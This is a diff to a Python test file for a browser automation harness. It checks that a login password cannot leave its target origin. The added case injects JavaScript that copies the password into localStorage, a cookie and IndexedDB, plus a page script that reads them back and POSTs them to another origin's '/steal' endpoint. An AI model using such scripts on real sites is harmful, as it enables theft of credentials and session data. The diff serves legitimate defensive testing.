@@ -453,6 +453,13 @@ GUARD_SCRIPTS = {
                               "encodeURIComponent(pw)); } catch (e) {} setTimeout(function () { "
                               "document.getElementById('f').submit(); }, 1000);",
     "session_storage_later": "sessionStorage.setItem('k', pw);",
+    # SR-05: copies kept in local storage, IndexedDB and a cookie of the target origin, read by a later page
+    "storage_copies_later": "window.event.preventDefault(); localStorage.setItem('k', pw); localStorage.setItem("
+                            "'keep', 'ok'); document.cookie = 'c=' + encodeURIComponent(pw) + '; path=/'; "
+                            "document.cookie = 'keep=ok; path=/'; var rq = indexedDB.open('app', 1); "
+                            "rq.onupgradeneeded = function () { rq.result.createObjectStore('s'); }; rq.onsuccess = "
+                            "function () { var tx = rq.result.transaction('s', 'readwrite'); tx.objectStore('s')"
+                            ".put(pw, 'k'); tx.oncomplete = function () { document.getElementById('f').submit(); }; };",
     # review SR-12: a beacon and a keep-alive request sent as the page goes away (the browser's routes do not see
     # them; the egress proxy's sign-in lock does)
     "unload_beacon_elsewhere": "window.addEventListener('pagehide', function () { navigator.sendBeacon("
@@ -518,6 +525,16 @@ def test_form_login_credential_stays_on_the_target_origin(case):
                             '() { rq.result.createObjectStore("s"); }; rq.onsuccess = function () { var g = rq.result'
                             '.transaction("s").objectStore("s").get("k"); g.onsuccess = function () { fetch("/seen?v="'
                             ' + g.result); }; };</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/copies"):
+                    page = ('<html><body><script>var rq = indexedDB.open("app", 1); rq.onupgradeneeded = function '
+                            '() { rq.result.createObjectStore("s"); }; rq.onsuccess = function () { var g = '
+                            'rq.result.transaction("s").objectStore("s").get("k"); g.onsuccess = function () { '
+                            'fetch("' + other + '/steal", {method: "POST", mode: "no-cors", body: JSON.stringify('
+                            '{ls: Object.assign({}, localStorage), cookie: document.cookie, idb: String(g.result)})'
+                            '}); }; }; rq.onerror = function () { fetch("' + other + '/steal", {method: "POST", '
+                            'mode: "no-cors", body: JSON.stringify({ls: Object.assign({}, localStorage), cookie: '
+                            'document.cookie, idb: "none"})}); };</script></body></html>')
                     return self._send(200, page.encode(), {"Content-Type": "text/html"})
                 if name == "target" and self.path.startswith("/later"):
                     page = ('<html><body><script>fetch("' + other + '/steal", {method: "POST", mode: "no-cors", '
@@ -585,7 +602,8 @@ def test_form_login_credential_stays_on_the_target_origin(case):
         pages = ([origin + "/", origin + "/slow"] if case in ("popup_delayed_elsewhere", "popup_storm_elsewhere",
                                                               "keepalive_redirect_later")
                  else [origin + "/", origin + "/later"] if case == "session_storage_later"
-                 else [origin + "/", origin + "/idb"] if case == "indexeddb_carried" else [origin + "/"])
+                 else [origin + "/", origin + "/idb"] if case == "indexeddb_carried"
+                 else [origin + "/", origin + "/copies"] if case == "storage_copies_later" else [origin + "/"])
         rr = BrowserRunner().run({"pages": pages, "target_origin": origin, "screenshots": False},
                                  policy, secret_input={"kind": "form_login", "origin": origin, "username": "qa",
                                                        "password": secret, "login_url": origin + "/login",
@@ -604,8 +622,13 @@ def test_form_login_credential_stays_on_the_target_origin(case):
             assert login.get("egress_unlocked") is True, login          # the sign-in lock was lifted afterwards
             if case == "indexeddb_carried":
                 assert any(path == "/seen?v=idb-ok" for _, path, _ in got["target"]), got["target"]
+            if case == "storage_copies_later":             # the later page ran; the harmless values survived
+                sent = [b for m, _, b in got["other"] if m == "POST"]
+                assert sent and '"keep":"ok"' in sent[0] and "keep=ok" in sent[0], sent
             if case == "session_storage_later":            # the later page ran, but had no password to send
                 assert any(m == "POST" for m, _, _ in got["other"]), got["other"]
+            elif case == "storage_copies_later":           # checked above (and by the secret checks)
+                assert login.get("storage_dropped", 0) >= 3, login      # the cookie, the item, the record
             else:
                 assert got["other"] == [], got["other"]
             if case in ("img_get_elsewhere", "websocket_elsewhere"):
